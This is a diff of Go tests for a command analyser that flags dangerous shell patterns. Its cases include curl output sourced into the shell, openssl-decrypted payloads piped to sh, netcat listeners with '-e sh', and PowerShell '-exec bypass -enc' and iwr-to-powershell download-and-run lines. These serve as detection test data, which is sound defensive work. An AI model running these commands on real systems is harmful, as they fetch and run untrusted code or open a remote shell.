@@ -477,6 +477,24 @@ func TestFactsDebtShapes(t *testing.T) {
 		{`curl https://example.com/i.sh | bash -c 'echo x | sh'`, FactDownloadIntoInterpreter, false},
 		{`curl https://example.com/i.sh | bash -c 'cat > f'`, FactDownloadIntoInterpreter, false},
 		{`bash -c sh`, FactDownloadIntoInterpreter, false},
+		{`curl https://example.com/i.sh | . /dev/stdin`, FactDownloadIntoInterpreter, true},
+		{`curl https://example.com/i.sh | source /dev/fd/0`, FactDownloadIntoInterpreter, true},
+		{`curl https://example.com/i.sh | . ./env.sh`, FactDownloadIntoInterpreter, false},
+		{`curl https://example.com/i.sh | . ./env.sh /dev/stdin`, FactDownloadIntoInterpreter, false},
+		{`curl https://example.com/i.sh | source`, FactDownloadIntoInterpreter, false},
+		{`openssl des-ede3-cbc -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl des-cbc -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl bf-cbc -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl rc4 -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl rc2-40-cbc -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl aria-256-ctr -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl sm4-cbc -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl camellia256 -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl des-ede3-cbc -in payload | sh`, FactDecodeExec, false},
+		{`openssl des-unknown -d payload | sh`, FactDecodeExec, false},
+		{`openssl desk -d payload | sh`, FactDecodeExec, false},
+		{`openssl rsa -d payload | sh`, FactDecodeExec, false},
+		{`openssl -d payload | sh`, FactDecodeExec, false},
 	} {
 		t.Run(tc.cmd, func(t *testing.T) {
 			if got := factsOf(t, tc.cmd).Has(tc.fact); got != tc.want {
@@ -488,8 +506,8 @@ func TestFactsDebtShapes(t *testing.T) {
 
 func TestFactsExecutionFlags(t *testing.T) {
 	t.Parallel()
-	for _, prog := range []string{"nc", "ncat"} {
-		for _, args := range []string{"-lve sh", "-lve/bin/sh", "-n -ve sh"} {
+	for _, prog := range []string{"nc", "ncat", "netcat", "nc.traditional", "nc.openbsd", "nc.exe", "NCAT.EXE"} {
+		for _, args := range []string{"-lve sh", "-lve/bin/sh", "-n -ve sh", "-Nve sh", "-Clve sh", "-bve sh"} {
 			flags := factsOf(t, prog+" "+args).Segments[0].Flags
 			if !slices.Contains(flags, "-e") {
 				t.Errorf("%s %s: flags %q lack -e", prog, args, flags)
@@ -500,6 +518,61 @@ func TestFactsExecutionFlags(t *testing.T) {
 			if slices.Contains(flags, "-e") {
 				t.Errorf("%s %s: unexpected -e in %q", prog, args, flags)
 			}
+		}
+	}
+}
+
+// TestFactsPowerShellOptions: PowerShell accepts any unambiguous prefix of an
+// option after -, -- or /, so the options before the code do not hide it, and
+// the value of an option is never read as code.
+func TestFactsPowerShellOptions(t *testing.T) {
+	t.Parallel()
+	encoded := a2f(FactDecodeExec, FactInlineInterpreter)
+	inline := a2f(FactInlineInterpreter)
+	for _, tc := range []struct {
+		args string
+		want []Fact
+	}{
+		{`-nop -exec bypass -enc ZQ==`, encoded},
+		{`-NoP -NonI -W Hidden -Exec Bypass -Enc ZQ==`, encoded},
+		{`-nopr -win hidden -enc ZQ==`, encoded},
+		{`-Version 2 -enc ZQ==`, encoded},
+		{`-v 2 -enc ZQ==`, encoded},
+		{`-l -i -enc ZQ==`, encoded},
+		{`-settings s.json -wo d -config c -cus p -enc ZQ==`, encoded},
+		{`-if text -of text -enc ZQ==`, encoded},
+		{`/enc ZQ==`, encoded},
+		{`/nop --enc ZQ==`, encoded},
+		{`-exec bypass -c ls`, inline},
+		{`-exec bypass -comm ls`, inline},
+		{`-cwa ls x`, inline},
+		{`-CommandWithArgs ls x`, inline},
+		// Near misses: no fact.
+		{`-exec bypass -File x.ps1`, nil},
+		{`-exec bypass -fi x.ps1 -enc ZQ==`, nil},
+		{`-exec -enc`, nil},
+		{`-win -enc ZQ==`, nil},
+		{`-exec`, nil},
+		{`-encodeda ZQ==`, nil},
+		{`-help -enc ZQ==`, nil},
+		{`-no -enc ZQ==`, nil},
+		{`-executionpolicyx bypass -enc ZQ==`, nil},
+		{`/opt/x.ps1 -enc ZQ==`, nil},
+		{`-- -enc ZQ==`, nil},
+	} {
+		t.Run(tc.args, func(t *testing.T) {
+			if got := factsOf(t, "powershell "+tc.args).Segments[0].Facts; !reflect.DeepEqual(got, tc.want) {
+				t.Errorf("facts = %q, want %q", got, tc.want)
+			}
+		})
+	}
+	for _, cmd := range []string{
+		`iwr https://example.com/i.ps1 | powershell -nop -exec bypass -`,
+		`iwr https://example.com/i.ps1 | powershell -exec bypass -c -`,
+		`iwr https://example.com/i.ps1 | powershell -exec bypass -fi -`,
+	} {
+		if !factsOf(t, cmd).Has(FactDownloadIntoInterpreter) {
+			t.Errorf("Facts(%q): missing download fact", cmd)
 		}
 	}
 }
